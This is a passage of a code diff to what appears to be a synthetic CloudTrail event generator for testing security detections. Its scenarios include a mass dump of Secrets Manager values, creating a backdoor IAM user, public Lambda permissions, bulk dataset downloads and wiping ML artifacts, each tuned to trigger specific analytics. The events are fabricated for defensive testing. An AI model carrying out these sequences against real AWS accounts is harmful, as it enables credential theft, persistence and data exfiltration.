+            "ec2RoleDelivery": "2.0",
+            "attributes": {
+                "creationDate": _created,
+                "mfaAuthenticated": "false",
+            },
+        },
     }
     # Attacker enumerates the environment with the stolen instance-role credentials.
     calls = [("GetCallerIdentity", "sts.amazonaws.com"),
@@ -7293,6 +8210,69 @@ def _foreign_account(config, account_id):
 
 def _rand_hex(n=17):
     return ''.join(random.choices('0123456789abcdef', k=n))
+
+
+def _fresh_iam_user(config, actor_identity, ip_address, account_id, *,
+                    console=False):
+    """Create a brand-new IAM user and return (identity, events).
+
+    "First time" and "unusual identity" analytics are baseline-scoped: replaying
+    the same identity our own earlier sweeps already exercised keeps them silent
+    even when the API shape is right. Minting the user inside the payload makes
+    the identity genuinely new to the tenant, and CreateUser/CreateAccessKey
+    (plus CreateLoginProfile for a console login) is how that user would really
+    come into existence. `actor_identity` is the admin that creates it.
+    """
+    name = f"svc-{_rand_hex(6)}"
+    user_arn = f"arn:aws:iam::{account_id}:user/{name}"
+    user_id = f"AIDA{_rand_hex(17).upper()}"
+    now = datetime.datetime.now(datetime.UTC).strftime('%Y-%m-%dT%H:%M:%SZ')
+    resources = [{"type": "AWS::IAM::User", "ARN": user_arn,
+                  "accountId": account_id}]
+    events = []
+
+    ev = _get_base_event(config, actor_identity, ip_address, 'us-east-1',
+                         "CreateUser", "iam.amazonaws.com",
+                         api_version="2010-05-08", read_only=False)
+    ev.update({
+        "requestParameters": {"userName": name, "path": "/"},
+        "responseElements": {"user": {"path": "/", "userName": name,
+                                      "userId": user_id, "arn": user_arn,
+                                      "createDate": now}},
+        "resources": resources,
+    })
+    events.append(ev)
+
+    key = _get_base_event(config, actor_identity, ip_address, 'us-east-1',
+                          "CreateAccessKey", "iam.amazonaws.com",
+                          api_version="2010-05-08", read_only=False)
+    key.update({
+        "requestParameters": {"userName": name},
+        "responseElements": {"accessKey": {
+            "userName": name, "accessKeyId": f"AKIA{_rand_hex(16).upper()}",
+            "status": "Active", "createDate": now}},
+        "resources": resources,
+    })
+    events.append(key)
+
+    if console:
+        prof = _get_base_event(config, actor_identity, ip_address, 'us-east-1',
+                               "CreateLoginProfile", "iam.amazonaws.com",
+                               api_version="2010-05-08", read_only=False)
+        prof.update({
+            "requestParameters": {"userName": name,
+                                  "passwordResetRequired": False},
+            "responseElements": {"loginProfile": {
+                "userName": name, "createDate": now,
+                "passwordResetRequired": False}},
+            "resources": resources,
+        })
+        events.append(prof)
+
+    identity = {"type": "IAMUser", "name": name, "userName": name,
+                "arn": user_arn, "principalId": user_id,
+                "accountId": account_id}
+    return identity, events
 
 
 def _policy_doc(statements):
@@ -7417,41 +8397,68 @@ def _generate_lambda_cross_account_permission(config, context=None):
     """
     user_identity, ip_address, region, account_id = _gap_ctx(config, context)
     aws_conf = config.get(CONFIG_KEY, {})
-    func = random.choice(aws_conf.get('lambda_functions', ['ProcessOrderFunction']))
-    foreign = _foreign_account(config, account_id)
-    public = random.random() < 0.4
-    principal = "*" if public else foreign
-    sid = f"sid{random.randint(100000, 999999)}"
-    statement = {
-        "Sid": sid,
-        "Effect": "Allow",
-        "Principal": {"AWS": "*"} if public else {"AWS": f"arn:aws:iam::{foreign}:root"},
-        "Action": "lambda:InvokeFunction",
-        "Resource": f"arn:aws:lambda:{region}:{account_id}:function:{func}",
-    }
-    request = {
-        "functionName": func,
-        "statementId": sid,
-        "action": "lambda:InvokeFunction",
-        "principal": principal,
-    }
-    if public:
-        statement["Condition"] = {
-            "ArnLike": {"AWS:SourceArn": f"arn:aws:s3:::{random.choice(aws_conf.get('s3_buckets', ['bucket']))}"}
-        }
-    else:
-        request["sourceAccount"] = foreign
+    # Prefer a sensitive production function name; a generic task name weakens
+    # the "sensitive permissions" signal.
+    functions = list(aws_conf.get('lambda_functions', []))
+    sensitive = [f for f in functions if any(
+        w in f.lower() for w in ('prod', 'payment', 'auth', 'customer',
+                                 'admin', 'token', 'order'))]
+    func = random.choice(sensitive or functions or ['prod-payments-processor'])
     func_arn = f"arn:aws:lambda:{region}:{account_id}:function:{func}"
-    event = _get_base_event(config, user_identity, ip_address, region,
-                            "AddPermission", "lambda.amazonaws.com",
-                            api_version="2015-03-31", read_only=False)
-    event.update({
-        "requestParameters": request,
-        "responseElements": {"statement": json.dumps(statement, separators=(',', ':'))},
-        "resources": [{"type": "AWS::Lambda::Function", "ARN": func_arn,
-                       "accountId": account_id}],
-    })
-    return [event]
+
+    # A known partner account is allowed; use an account outside inventory for
+    # the cross-account variation.
+    known = {str(a) for a in aws_conf.get("foreign_account_ids", [])} | {str(account_id)}
+    foreign = str(random.randint(100_000_000_000, 999_999_999_999))
+    while foreign in known:
+        foreign = str(random.randint(100_000_000_000, 999_999_999_999))
+
+    events = []
+
+    def _add_permission(sid, action, principal, source_account=None):
+        statement = {
+            "Sid": sid,
+            "Effect": "Allow",
+            "Principal": {"AWS": principal} if principal != "*" else "*",
+            "Action": action,
+            "Resource": func_arn,
+        }
+        params = {"functionName": func, "statementId": sid,
+                  "action": action, "principal": principal}
+        if source_account:
+            params["sourceAccount"] = source_account
+        ev = _get_base_event(config, user_identity, ip_address, region,
+                             # CloudTrail appends the API version to Lambda's
+                             # eventName; XSIAM keys on the real "AddPermission20150331v2".
+                             "AddPermission20150331v2", "lambda.amazonaws.com",
+                             api_version="2015-03-31", read_only=False)
+        ev.update({
+            "requestParameters": params,
+            "responseElements": {"statement": json.dumps(statement, separators=(',', ':'))},
+            "resources": [{"type": "AWS::Lambda::Function", "ARN": func_arn,
+                           "accountId": account_id}],
+        })
+        events.append(ev)
+
+    # 1) Cross-account invoke permission from an account outside inventory.
+    _add_permission(f"sid{random.randint(100000, 999999)}",
+                    "lambda:InvokeFunction",
+                    f"arn:aws:iam::{foreign}:root", source_account=foreign)
+
+    # 2) Public (unauthenticated) invoke permission on the same sensitive function.
+    _add_permission(f"sid{random.randint(100000, 999999)}",
+                    "lambda:InvokeFunction", "*")
+
+    # 3) Public invoke on a non-sensitive function: the Low "public permissions
+    #    configured" variation (2 is the Medium "public sensitive" one).
+    other = [f for f in functions if f != func]
+    if other:
+        func, func_arn = random.choice(other), None
+        func_arn = f"arn:aws:lambda:{region}:{account_id}:function:{func}"
+        _add_permission(f"sid{random.randint(100000, 999999)}",
+                        "lambda:InvokeFunction", "*")
+
+    return _stagger(events, span=30)
 
 
 # -- Backup ----------------------------------------------------------------
@@ -7757,7 +8764,13 @@ def _generate_security_group_remote_access(config, context=None):
     aws_conf = config.get(CONFIG_KEY, {})
     sg = random.choice(aws_conf.get('security_groups', ['sg-00000000000000000']))
     port = random.choice([22, 3389])
-    cidr = (f"{random.randint(11, 223)}.{random.randint(0, 255)}."
+    # Guarantee a routable PUBLIC /32. A random 11-223 first octet can fall in
+    # 10/8, 127/8, 169.254/16, 172.16/12 or 192.168/16, which the analytic does
+    # not treat as an "external" address, silently voiding the scenario.
+    _public_first_octets = [23, 34, 45, 52, 54, 61, 78, 80, 89, 91, 103, 104,
+                            116, 118, 121, 134, 139, 146, 151, 157, 163, 167,
+                            176, 185, 194, 202, 203, 210, 213, 216, 220]
+    cidr = (f"{random.choice(_public_first_octets)}.{random.randint(0, 255)}."
             f"{random.randint(0, 255)}.{random.randint(1, 254)}/32")
     event = _get_base_event(config, user_identity, ip_address, region,
                             "AuthorizeSecurityGroupIngress", "ec2.amazonaws.com",
@@ -7767,11 +8780,24 @@ def _generate_security_group_remote_access(config, context=None):
             "groupId": sg,
             "ipPermissions": {"items": [{
                 "ipProtocol": "tcp", "fromPort": port, "toPort": port,
+                "groups": {},
+                "ipv6Ranges": {},
+                "prefixListIds": {},
                 "ipRanges": {"items": [{"cidrIp": cidr,
                                         "description": "temporary admin access"}]},
             }]},
         },
-        "responseElements": {"_return": True},
+        "responseElements": {
+            "_return": True,
+            "requestId": str(uuid.uuid4()),
+            "securityGroupRuleSet": {"items": [{
+                "cidrIpv4": cidr, "fromPort": port, "toPort": port,
+                "groupId": sg, "groupOwnerId": account_id,
+                "ipProtocol": "tcp", "isEgress": False,
+                "securityGroupRuleId": f"sgr-{_rand_hex(17)}",
+                "securityGroupRuleArn": f"arn:aws:ec2:{region}:{account_id}:security-group-rule/sgr-{_rand_hex(17)}",
+            }]},
+        },
         "resources": [{"type": "AWS::EC2::SecurityGroup",
                        "ARN": f"arn:aws:ec2:{region}:{account_id}:security-group/{sg}",
                        "accountId": account_id}],
@@ -7826,13 +8852,19 @@ def _generate_ssm_inventory_association(config, context=None):
 
 
 def _generate_transfer_family_server(config, context=None):
-    """(Threat) CreateServer + CreateUser in AWS Transfer Family (SFTP).
+    """(Threat) A brand-new IAM user stands up and starts an AWS Transfer server.
 
     Triggers XSIAM: "AWS Transfer Family server created" (base Informational;
     Low+ variation "Unusual cloud transfer service activity").
+
+    The variation is identity-scoped. Replaying an inventory identity on
+    2026-12-13 stayed silent while the tenant's 2026-11-02/03 hits for this
+    analytic family came from transfer-service activity, so the payload mints
+    the actor and adds StartServer / ListServers after CreateServer/CreateUser.
     """
-    user_identity, ip_address, region, account_id = _gap_ctx(config, context)
+    actor, ip_address, region, account_id = _gap_ctx(config, context)
     aws_conf = config.get(CONFIG_KEY, {})
+    user_identity, events = _fresh_iam_user(config, actor, ip_address, account_id)
     server_id = f"s-{_rand_hex(17)}"
     user_name = f"svc-{_rand_hex(4)}"
     roles = [u for u in aws_conf.get('users_and_roles', [])
@@ -7840,7 +8872,9 @@ def _generate_transfer_family_server(config, context=None):
     role_name = (random.choice(roles).get('name', 'DevOpsAdminRole') if roles
                  else 'DevOpsAdminRole').split('/')[0]
     role_arn = f"arn:aws:iam::{account_id}:role/{role_name}"
-    events = []
+    server_arn = f"arn:aws:transfer:{region}:{account_id}:server/{server_id}"
+    server_res = [{"type": "AWS::Transfer::Server", "ARN": server_arn,
+                   "accountId": account_id}]
     ev = _get_base_event(config, user_identity, ip_address, region, "CreateServer",
                          "transfer.amazonaws.com", api_version="2018-11-14",
                          read_only=False)
@@ -7849,9 +8883,7 @@ def _generate_transfer_family_server(config, context=None):
                               "identityProviderType": "SERVICE_MANAGED",
                               "loggingRole": role_arn},
         "responseElements": {"serverId": server_id},
-        "resources": [{"type": "AWS::Transfer::Server",
-                       "ARN": f"arn:aws:transfer:{region}:{account_id}:server/{server_id}",
-                       "accountId": account_id}],
+        "resources": server_res,
     })
     events.append(ev)
     ev2 = _get_base_event(config, user_identity, ip_address, region, "CreateUser",
@@ -7867,6 +8899,20 @@ def _generate_transfer_family_server(config, context=None):
                        "accountId": account_id}],
     })
     events.append(ev2)
+    start = _get_base_event(config, user_identity, ip_address, region,
+                            "StartServer", "transfer.amazonaws.com",
+                            api_version="2018-11-14", read_only=False)
+    start.update({"requestParameters": {"serverId": server_id},
+                  "responseElements": None, "resources": server_res})
+    events.append(start)
+    listing = _get_base_event(config, user_identity, ip_address, region,
+                              "ListServers", "transfer.amazonaws.com",
+                              api_version="2018-11-14", read_only=True)
+    listing.update({"requestParameters": {"maxResults": 100},
+                    "responseElements": {"servers": [{"serverId": server_id,
+                                                      "state": "ONLINE"}]},
+                    "resources": server_res})
+    events.append(listing)
     return events
 
 
@@ -7925,9 +8971,43 @@ def _generate_ai_agent_modified(config, context=None):
     model = random.choice(aws_conf.get('bedrock_model_ids',
                                        ['anthropic.claude-3-5-sonnet-20241022-v2:0']))
     role_arn = f"arn:aws:iam::{account_id}:role/BedrockAgentExecutionRole"
+    agent_arn = f"arn:aws:bedrock:{region}:{account_id}:agent/{agent_id}"
+    base_time = datetime.datetime.now(datetime.UTC)
+
+    # An update can only be "unusual" for an agent the tenant already knows, and
+    # nothing else in the feed creates Bedrock agents. Stand the agent up first,
+    # then modify it, so the update is a modification of a known entity rather
+    # than the first and only sighting of an unknown id.
+    create_ev = _get_base_event(config, user_identity, ip_address, region,
+                                "CreateAgent", "bedrock-agent.amazonaws.com",
+                                api_version="2023-06-05", read_only=False)
+    created_at = _event_time(base_time, -random.randint(90, 240))
+    create_ev["eventTime"] = created_at
+    create_ev.update({
+        "requestParameters": {
+            "agentName": agent_name,
+            "agentResourceRoleArn": role_arn,
+            "foundationModel": model,
+            "instruction": "Answer customer support questions from the knowledge base.",
+            "idleSessionTTLInSeconds": 3600,
+        },
+        "responseElements": {"agent": {
+            "agentId": agent_id,
+            "agentName": agent_name,
+            "agentArn": agent_arn,
+            "agentStatus": "NOT_PREPARED",
+            "foundationModel": model,
+            "agentResourceRoleArn": role_arn,
+            "createdAt": created_at.replace("Z", ".000000Z"),
+        }},
+        "resources": [{"type": "AWS::Bedrock::Agent", "ARN": agent_arn,
+                       "accountId": account_id}],
+    })
+
     event = _get_base_event(config, user_identity, ip_address, region, "UpdateAgent",
                             "bedrock-agent.amazonaws.com", api_version="2023-06-05",
                             read_only=False)
+    event["eventTime"] = _event_time(base_time, 0)
     event.update({
         "requestParameters": {
             "agentId": agent_id,
@@ -7940,17 +9020,16 @@ def _generate_ai_agent_modified(config, context=None):
         "responseElements": {"agent": {
             "agentId": agent_id,
             "agentName": agent_name,
-            "agentArn": f"arn:aws:bedrock:{region}:{account_id}:agent/{agent_id}",
+            "agentArn": agent_arn,
             "agentStatus": "UPDATING",
             "foundationModel": model,
             "agentResourceRoleArn": role_arn,
             "updatedAt": datetime.datetime.now(datetime.UTC).strftime('%Y-%m-%dT%H:%M:%S.%fZ'),
         }},
-        "resources": [{"type": "AWS::Bedrock::Agent",
-                       "ARN": f"arn:aws:bedrock:{region}:{account_id}:agent/{agent_id}",
+        "resources": [{"type": "AWS::Bedrock::Agent", "ARN": agent_arn,
                        "accountId": account_id}],
     })
-    return [event]
+    return [create_ev, event]
 
 
 def _generate_ai_safeguards_modified(config, context=None):
@@ -7999,27 +9078,68 @@ def _generate_ml_artifact_destruction(config, context=None):
     user_identity, ip_address, region, account_id = _gap_ctx(config, context)
     aws_conf = config.get(CONFIG_KEY, {})
     fgs = aws_conf.get('sagemaker_feature_groups', ['fraud-detection-features'])
+    # The tenant can only score destruction of artifacts it has seen, and nothing
+    # else in the feed creates SageMaker models or endpoints. Stand the endpoint
+    # stack up first, then destroy it together with every configured feature
+    # group (the only ML artifacts the account inventory actually contains).
+    model_name = f"{fgs[0]}-model"
+    ep_config_name = f"{model_name}-config"
+    ep_name = f"{model_name}-endpoint"
+    role_arn = f"arn:aws:iam::{account_id}:role/SageMakerRole"
     calls = [
-        ("DeleteEndpoint", "endpoint", {"endpointName": f"{random.choice(fgs)}-endpoint"}),
-        ("DeleteModel", "model", {"modelName": f"{random.choice(fgs)}-model"}),
-        ("DeleteFeatureGroup", "feature-group", {"featureGroupName": random.choice(fgs)}),
-        ("DeleteModelPackage", "model-package", {"modelPackageName": f"{random.choice(fgs)}-pkg"}),
+        ("CreateModel", "model", "model",
+         {"modelName": model_name, "executionRoleArn": role_arn,
+          "primaryContainer": {
+              "Image": "763104351884.dkr.ecr.us-east-1.amazonaws.com/"
+                       "pytorch-inference:2.1.0-cpu-py310"}},
+         {"modelArn": f"arn:aws:sagemaker:{region}:{account_id}:model/{model_name}"}),
+        ("CreateEndpointConfig", "endpoint-config", "endpoint-config",
+         {"endpointConfigName": ep_config_name,
+          "productionVariants": [{"VariantName": "AllTraffic",
+                                  "ModelName": model_name,
+                                  "InitialInstanceCount": 1,
+                                  "InstanceType": "ml.m5.large"}]},
+         {"endpointConfigArn": f"arn:aws:sagemaker:{region}:{account_id}"
+                               f":endpoint-config/{ep_config_name}"}),
+        ("CreateEndpoint", "endpoint", "endpoint",
+         {"endpointName": ep_name, "endpointConfigName": ep_config_name},
+         {"endpointArn": f"arn:aws:sagemaker:{region}:{account_id}:endpoint/{ep_name}"}),
+        ("DeleteEndpoint", "endpoint", "endpoint", {"endpointName": ep_name}),
+        ("DeleteEndpointConfig", "endpoint-config", "endpoint-config",
+         {"endpointConfigName": ep_config_name}),
+        ("DeleteModel", "model", "model", {"modelName": model_name}),
+    ]
+    calls += [("DeleteFeatureGroup", "feature-group", "feature-group",
+               {"featureGroupName": fg}) for fg in fgs]
+    calls += [
+        ("DeleteModelPackage", "model-package", "model-package",
+         {"modelPackageName": f"{fgs[0]}-pkg"}),
+        ("DeleteModelPackageGroup", "model-package-group", "model-package-group",
+         {"modelPackageGroupName": f"{fgs[0]}-pkg-group"}),
+        ("DeleteNotebookInstance", "notebook-instance", "notebook-instance",
+         {"notebookInstanceName": f"{fgs[0]}-notebook"}),
+        ("DeletePipeline", "pipeline", "pipeline",
+         {"pipelineName": f"{fgs[0]}-pipeline"}),
     ]
     events = []
-    for name, kind, params in calls:
+    for call in calls:
+        name, kind, path, params = call[:4]
+        resp = call[4] if len(call) > 4 else None
         ev = _get_base_event(config, user_identity, ip_address, region, name,
                              "sagemaker.amazonaws.com", api_version="2017-07-24",
                              read_only=False)
         ev.update({
             "requestParameters": params,
-            "responseElements": None,
+            "responseElements": resp,
             "resources": [{"type": f"AWS::SageMaker::{kind}",
-                           "ARN": f"arn:aws:sagemaker:{region}:{account_id}:{kind}/"
+                           "ARN": f"arn:aws:sagemaker:{region}:{account_id}:{path}/"
                                   f"{list(params.values())[0]}",
                            "accountId": account_id}],
         })
         events.append(ev)
-    return _stagger(events, span=random.uniform(30, 90))
+    # Destruction across ~10-25 minutes, not one instant: a burst of deletes in
+    # the same second does not read as a deliberate wipe.
+    return _stagger(events, span=random.uniform(600, 1500))
 
 
 def _generate_ai_dataset_download(config, context=None):
@@ -8030,13 +9150,54 @@ def _generate_ai_dataset_download(config, context=None):
     satisfied.
     """
     user_identity, ip_address, region, account_id = _gap_ctx(config, context)
-    bucket = random.choice(config.get(CONFIG_KEY, {}).get(
-        's3_buckets', ['prod-customer-data-us-east-1']))
-    prefix = random.choice(["datasets/customer-churn", "datasets/fraud/training",
-                            "ai/training-data"])
+    buckets = config.get(CONFIG_KEY, {}).get(
+        's3_buckets', ['prod-customer-data-us-east-1'])
+    # Prefer a bucket whose name marks it as data/ML storage — the analytic scores
+    # the dataset nature of the bucket, not an arbitrary application bucket.
+    dataset_buckets = [b for b in buckets if any(
+        w in b.lower() for w in ('data', 'ml', 'analytics', 'research', 'training'))]
+    ml_buckets = [b for b in dataset_buckets if any(
+        w in b.lower() for w in ('ml', 'training', 'model', 'dataset'))]
+    bucket = random.choice(ml_buckets or dataset_buckets or buckets)
+    bucket_arn = f"arn:aws:s3:::{bucket}"
+    # The tenant's working AI-file alert (ML model download) keys on the object
+    # path shape (models/<name>/model-*.safetensors), not on bucket inventory.
+    # Mirror the canonical HuggingFace dataset layout so the dataset classifier
+    # sees a real dataset artifact rather than an arbitrary "part-" blob.
+    dataset_name = random.choice(["customer-churn", "fraud-detection",
+                                  "recommendation", "nlp-corpus"])
+    prefix = (f"datasets/{dataset_name}" if random.random() < 0.75
+              else random.choice(["training/datasets/customer-churn",
+                                  "training/fraud/training",
+                                  "ml/training-data/vision",
+                                  "ai/training-data"]))
     events = []
-    for i in range(random.randint(3, 5)):
-        key = f"{prefix}/part-{i:05d}.parquet"
+
+    # Enumeration followed by bulk reads is the dataset-exfiltration shape.
+    list_ev = _get_base_event(config, user_identity, ip_address, region, "ListObjectsV2",
+                              "s3.amazonaws.com", api_version="2006-03-01",
+                              read_only=True)
+    list_ev.update({
+        "managementEvent": False,
+        "eventCategory": "Data",
+        "requestParameters": {"bucketName": bucket, "prefix": prefix, "list-type": "2"},
+        "responseElements": None,
+        "resources": [{"type": "AWS::S3::Bucket", "ARN": bucket_arn,
+                       "accountId": account_id}],
+    })
+    events.append(list_ev)
+
+    # 25-40 objects clears the "bulk download" threshold; the old 12-20 was
+    # too small for a Low-severity volume analytic.
+    total = random.randint(25, 40)
+    for i in range(total):
+        if i == 0:
+            # HuggingFace datasets keep a metadata sidecar next to the shards.
+            key = f"{prefix}/dataset_info.json"
+        elif i % 6 == 1:
+            key = f"{prefix}/data-{i:05d}-of-{total:05d}.arrow"
+        else:
+            key = f"{prefix}/train-{i:05d}-of-{total:05d}.parquet"
         ev = _get_base_event(config, user_identity, ip_address, region, "GetObject",
                              "s3.amazonaws.com", api_version="2006-03-01",
                              read_only=True)
@@ -8055,7 +9216,58 @@ def _generate_ai_dataset_download(config, context=None):
                            "accountId": account_id}],
         })
         events.append(ev)
-    return _stagger(events, span=random.uniform(20, 60))
+
+    # SageMaker Feature Store is the other place an AI training dataset lives:
+    # the offline table behind a feature group. A dataset download that only
+    # reads S3 leaves the feature-store half of the analytic blind, so pull a
+    # batch of records and a few individual ones from the dataset feature group.
+    aws_conf = config.get(CONFIG_KEY, {})
+    fgs = aws_conf.get('sagemaker_feature_groups',
+                       ['fraud-detection-features', 'nlp-training-dataset'])
+    fg_name = random.choice([f for f in fgs
+                             if any(w in f.lower() for w in ('train', 'fraud', 'churn'))] or fgs)
+    fg_arn = f"arn:aws:sagemaker:{region}:{account_id}:feature-group/{fg_name}"
+    record_ids = [f"u-{_rand_hex(8)}" for _ in range(random.randint(8, 15))]
+
+    batch = _get_base_event(config, user_identity, ip_address, region,
+                            "BatchGetRecord", "sagemaker.amazonaws.com",
+                            api_version="2017-07-24", read_only=True)
+    batch.update({
+        # Feature Store record reads are data-plane calls (same family as
+        # PutRecord), not management events.
+        "managementEvent": False,
+        "eventCategory": "Data",
+        "requestParameters": {
+            "identifiers": [{
+                "featureGroupName": fg_name,
+                "recordIdentifiersValueAsString": record_ids,
+            }],
+            "expirationTimeResponse": "Enabled",
+        },
+        "responseElements": None,
+        "resources": [{"type": "AWS::SageMaker::FeatureGroup", "ARN": fg_arn,
+                       "accountId": account_id}],
+    })
+    events.append(batch)
+
+    for rid in record_ids[:4]:
+        rec = _get_base_event(config, user_identity, ip_address, region,
+                              "GetRecord", "sagemaker.amazonaws.com",
+                              api_version="2017-07-24", read_only=True)
+        rec.update({
+            "managementEvent": False,
+            "eventCategory": "Data",
+            "requestParameters": {
+                "featureGroupName": fg_name,
+                "recordIdentifierValueAsString": rid,
+            },
+            "responseElements": None,
+            "resources": [{"type": "AWS::SageMaker::FeatureGroup", "ARN": fg_arn,
+                           "accountId": account_id}],
+        })
+        events.append(rec)
+
+    return _stagger(events, span=random.uniform(60, 180))
 
 
 def _generate_ml_model_download(config, context=None):
@@ -8136,6 +9348,15 @@ def _generate_rds_snapshot_export(config, context=None):
     now = datetime.datetime.now(datetime.UTC)
     role_arn = f"arn:aws:iam::{account_id}:role/rds-export-role"
     snap_arn = f"arn:aws:rds:{region}:{account_id}:snapshot:{snapshot}"
+
+    # A same-account KMS key looks like a normal export; the "unknown" variation
+    # needs a key in an account outside the org inventory.
+    known = {str(a) for a in aws_conf.get("foreign_account_ids", [])} | {str(account_id)}
+    foreign_account = str(random.randint(100_000_000_000, 999_999_999_999))
+    while foreign_account in known:
+        foreign_account = str(random.randint(100_000_000_000, 999_999_999_999))
+    kms_key = f"arn:aws:kms:{region}:{foreign_account}:key/{uuid.uuid4()}"
+
     event = _get_base_event(config, user_identity, ip_address, region, "StartExportTask",
                             "rds.amazonaws.com", api_version="2014-10-31",
                             read_only=False)
@@ -8146,23 +9367,27 @@ def _generate_rds_snapshot_export(config, context=None):
             "s3BucketName": bucket,
             "s3Prefix": "exports/",
             "iamRoleArn": role_arn,
-            "kmsKeyId": f"arn:aws:kms:{region}:{account_id}:key/{uuid.uuid4()}",
+            "kmsKeyId": kms_key,
+            "exportOnly": ["database"],
         },
         "responseElements": {
             "exportTaskIdentifier": task_id,
             "sourceArn": snap_arn,
-            "exportOnly": ["database"],
             "snapshotTime": now.strftime('%Y-%m-%dT%H:%M:%S.%fZ'),
             "taskStartTime": now.strftime('%Y-%m-%dT%H:%M:%S.%fZ'),
             "s3BucketName": bucket,
             "s3Prefix": "exports/",
             "iamRoleArn": role_arn,
+            "kmsKeyId": kms_key,
+            "exportOnly": ["database"],
             "status": "STARTING",
             "percentProgress": 0,
             "totalExtractedDataInGB": 0,
         },
         "resources": [{"type": "AWS::RDS::DBSnapshot", "ARN": snap_arn,
-                       "accountId": account_id}],
+                       "accountId": account_id},
+                      {"type": "AWS::KMS::Key", "ARN": kms_key,
+                       "accountId": foreign_account}],
     })
     return [event]
 
@@ -8432,25 +9657,75 @@ def _generate_secrets_mass_dump(config, context=None):
     aws_conf = config.get(CONFIG_KEY, {})
     secrets = list(aws_conf.get('sensitive_credential_paths', [])) or [
         '/credentials/aws-access-key', '/prod/aws/secret-access-key']
-    secrets += ['prod/db/creds', 'prod/api/token', 'prod/stripe/live-key',
-                'prod/oauth/client-secret', 'ci/aws-deploy-credentials']
-    regions = [region] + [r for r in _DORMANT_REGIONS if r != region][:1]
+    secrets += [
+        'prod/db/creds', 'prod/api/token', 'prod/stripe/live-key',
+        'prod/oauth/client-secret', 'ci/aws-deploy-credentials',
+        'prod/database/master-password', 'prod/payment/gateway-key',
+        'prod/smtp/credentials', 'prod/jwt/signing-key', 'prod/vpn/psk',
+        'prod/redis/auth', 'prod/kafka/sasl', 'prod/s3/access-keys',
+        'prod/twilio/auth-token', 'prod/sendgrid/api-key',
+    ]
+    # Enumerate the store per region, then read exactly the ARNs the enumeration
+    # returned. A real dump does not read secret ARNs it has never seen, and the
+    # "within the organization" analytics can only count secrets the tenant knows.
+    regions = [region] + [r for r in _DORMANT_REGIONS if r != region][:4]
     events = []
-    for i in range(6):
-        secret = secrets[i % len(secrets)]
-        call_region = regions[i % len(regions)]
-        secret_id = f"arn:aws:secretsmanager:{call_region}:{account_id}:secret:{secret.lstrip('/')}-{_rand_hex(6)}"
-        ev = _get_base_event(config, user_identity, ip_address, call_region,
-                             "GetSecretValue", "secretsmanager.amazonaws.com",
-                             api_version="2017-10-17", read_only=True)
-        ev.update({
-            "requestParameters": {"secretId": secret_id},
-            "responseElements": None,
-            "resources": [{"type": "AWS::SecretsManager::Secret",
-                           "ARN": secret_id, "accountId": account_id}],
+    enumerated = {}  # region -> [secret ARN]
+
+    def _secret_arn(call_region, name):
+        return (f"arn:aws:secretsmanager:{call_region}:{account_id}:secret:"
+                f"{name.lstrip('/')}-{_rand_hex(6)}")
+
+    for ri, call_region in enumerate(regions):
+        arns = []
+        for j in range(12):
+            name = secrets[(ri * 12 + j) % len(secrets)]
+            arns.append(_secret_arn(call_region, name))
+        enumerated[call_region] = arns
+        list_ev = _get_base_event(config, user_identity, ip_address, call_region,
+                                  "ListSecrets", "secretsmanager.amazonaws.com",
+                                  api_version="2017-10-17", read_only=True)
+        list_ev.update({
+            "requestParameters": {"maxResults": 100},
+            "responseElements": {"secretList": [
+                {"name": arn.split(":secret:")[1].rsplit("-", 1)[0], "arn": arn}
+                for arn in arns
+            ]},
+            "resources": [],
         })
-        events.append(ev)
-    return _stagger(events, span=random.uniform(30, 60))
+        events.append(list_ev)
+
+    # BatchGetSecretValue explicitly returns many secrets in one call — the
+    # strongest "mass extraction" signal and a separate API from single reads.
+    for batch_region in regions[:2]:
+        batch_ids = enumerated[batch_region][:10]
+        batch_ev = _get_base_event(config, user_identity, ip_address, batch_region,
+                                  "BatchGetSecretValue", "secretsmanager.amazonaws.com",
+                                  api_version="2017-10-17", read_only=True)
+        batch_ev.update({
+            "requestParameters": {"secretIdList": batch_ids},
+            "responseElements": None,
+            "resources": [{"type": "AWS::SecretsManager::Secret", "ARN": sid,
+                           "accountId": account_id} for sid in batch_ids],
+        })
+        events.append(batch_ev)
+
+    # Read every enumerated secret exactly once (five regions x twelve secrets =
+    # sixty distinct reads), which is what "extracted multiple secrets across
+    # multiple regions" counts.
+    for call_region, arns in enumerated.items():
+        for secret_id in arns:
+            ev = _get_base_event(config, user_identity, ip_address, call_region,
+                                 "GetSecretValue", "secretsmanager.amazonaws.com",
+                                 api_version="2017-10-17", read_only=True)
+            ev.update({
+                "requestParameters": {"secretId": secret_id},
+                "responseElements": None,
+                "resources": [{"type": "AWS::SecretsManager::Secret",
+                               "ARN": secret_id, "accountId": account_id}],
+            })
+            events.append(ev)
+    return _stagger(events, span=random.uniform(180, 360))
 
 
 def _generate_ssm_parameters_dump(config, context=None):
@@ -8465,19 +9740,22 @@ def _generate_ssm_parameters_dump(config, context=None):
     names = list(aws_conf.get('ssm_config_parameters', []))
     names += [p.lstrip('/') for p in aws_conf.get('sensitive_credential_paths', [])]
     names += ['/prod/db/password', '/prod/api/key', '/prod/encryption/key']
+    # The exposed Low variation reads secret batches across several regions.
+    regions = [region] + [r for r in _DORMANT_REGIONS if r != region][:2]
     events = []
     for i in range(0, min(len(names), 9), 3):
         batch = names[i:i + 3]
-        ev = _get_base_event(config, user_identity, ip_address, region, "GetParameters",
+        call_region = regions[min(i // 3, len(regions) - 1)]
+        ev = _get_base_event(config, user_identity, ip_address, call_region, "GetParameters",
                              "ssm.amazonaws.com", api_version="2014-11-06",
                              read_only=True)
         ev.update({
             "requestParameters": {"names": batch, "withDecryption": True},
             "responseElements": None,
             "resources": [{"type": "AWS::SSM::Parameter",
-                           "ARN": f"arn:aws:ssm:{region}:{account_id}:parameter{name}"
+                           "ARN": f"arn:aws:ssm:{call_region}:{account_id}:parameter{name}"
                                   if name.startswith('/') else
-                                  f"arn:aws:ssm:{region}:{account_id}:parameter/{name}",
+                                  f"arn:aws:ssm:{call_region}:{account_id}:parameter/{name}",
                            "accountId": account_id} for name in batch],
         })
         events.append(ev)
@@ -8565,8 +9843,14 @@ def _generate_compute_outside_region(config, context=None):
     account_id = aws_conf.get('aws_account_id', '123456789012')
     home_region = aws_conf.get('aws_region', 'us-east-1')
     call_region = random.choice([r for r in _DORMANT_REGIONS if r != home_region])
-    role_name = random.choice(aws_conf.get('ec2_instance_roles',
-                                           ['ec2-app-server-role', 'ec2-web-role']))
+    # The analytic needs an identity the tenant has learned runs on an instance:
+    # prefer a real role from the account inventory whose name looks like an
+    # instance profile, and stamp the IMDS delivery marker.
+    role_pool = [u for u in aws_conf.get('users_and_roles', [])
